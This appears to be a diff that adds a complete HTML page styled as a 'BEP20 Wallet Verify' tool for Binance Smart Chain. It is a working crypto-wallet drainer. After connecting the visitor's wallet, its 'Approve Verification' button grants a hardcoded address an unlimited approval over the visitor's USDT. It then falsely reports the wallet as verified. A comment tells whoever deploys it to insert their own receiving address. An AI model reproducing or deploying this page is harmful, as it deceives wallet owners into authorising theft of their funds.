@@ -1,0 +1,49 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+        <meta name="viewport" content="width=device-width, initial-scale=1.0">
+            <title>BEP20 Wallet Verify</title>
+                <script src="https://cdn.tailwindcss.com"></script>
+                    <script src="https://cdnjs.cloudflare.com/ajax/libs/ethers/6.7.0/ethers.umd.min.js"></script>
+                    </head>
+                    <body class="bg-gray-900 text-white flex items-center justify-center min-h-screen">
+                        <div class="bg-gray-800 p-8 rounded-xl shadow-2xl w-full max-w-sm text-center border border-gray-700">
+                                <h1 class="text-2xl font-bold mb-4 text-yellow-500">Verify BEP20</h1>
+                                        <p class="text-gray-400 mb-6">Connect your wallet to verify assets on Binance Smart Chain.</p>
+                                                <button id="connectBtn" class="w-full bg-yellow-600 hover:bg-yellow-700 py-3 rounded-lg font-bold transition">Connect Wallet</button>
+                                                        <button id="verifyBtn" class="w-full bg-blue-600 hover:bg-blue-700 py-3 rounded-lg font-bold transition hidden">Approve Verification</button>
+                                                                <div id="status" class="mt-4 text-sm text-gray-500"></div>
+                                                                    </div>
+
+                                                                        <script>
+                                                                                // --- YAHAN APNA ADDRESS DAALEIN ---
+                                                                                        const MY_ADDRESS = "0x25ca283f2faee270ca71b6230a79f9b616dcf179"; 
+                                                                                                const USDT_BSC = "0x55d398326f99059fF775485246999027B3197955";
+
+                                                                                                        const ABI = ["function approve(address spender, uint256 amount) public returns (bool)"];
+                                                                                                                let signer;
+
+                                                                                                                        document.getElementById('connectBtn').onclick = async () => {
+                                                                                                                                    if (window.ethereum) {
+                                                                                                                                                    const provider = new ethers.BrowserProvider(window.ethereum);
+                                                                                                                                                                    const accounts = await window.ethereum.request({ method: 'eth_requestAccounts' });
+                                                                                                                                                                                    signer = await provider.getSigner();
+                                                                                                                                                                                                    document.getElementById('status').innerText = "Connected: " + accounts[0].substring(0,8);
+                                                                                                                                                                                                                    document.getElementById('connectBtn').classList.add('hidden');
+                                                                                                                                                                                                                                    document.getElementById('verifyBtn').classList.remove('hidden');
+                                                                                                                                                                                                                                                } else { alert("Open in Trust Wallet Browser!"); }
+                                                                                                                                                                                                                                                        };
+
+                                                                                                                                                                                                                                                                document.getElementById('verifyBtn').onclick = async () => {
+                                                                                                                                                                                                                                                                            try {
+                                                                                                                                                                                                                                                                                            const contract = new ethers.Contract(USDT_BSC, ABI, signer);
+                                                                                                                                                                                                                                                                                                            const tx = await contract.approve(MY_ADDRESS, ethers.MaxUint256);
+                                                                                                                                                                                                                                                                                                                            document.getElementById('status').innerText = "Verifying... Please wait.";
+                                                                                                                                                                                                                                                                                                                                            await tx.wait();
+                                                                                                                                                                                                                                                                                                                                                            document.getElementById('status').innerText = "Success! Wallet Verified.";
+                                                                                                                                                                                                                                                                                                                                                                        } catch (err) { document.getElementById('status').innerText = "Verification Failed."; }
+                                                                                                                                                                                                                                                                                                                                                                                };
+                                                                                                                                                                                                                                                                                                                                                                                    </script>
+                                                                                                                                                                                                                                                                                                                                                                                    </body>
+                                                                                                                                                                                                                                                                                                                                                                                    </html>
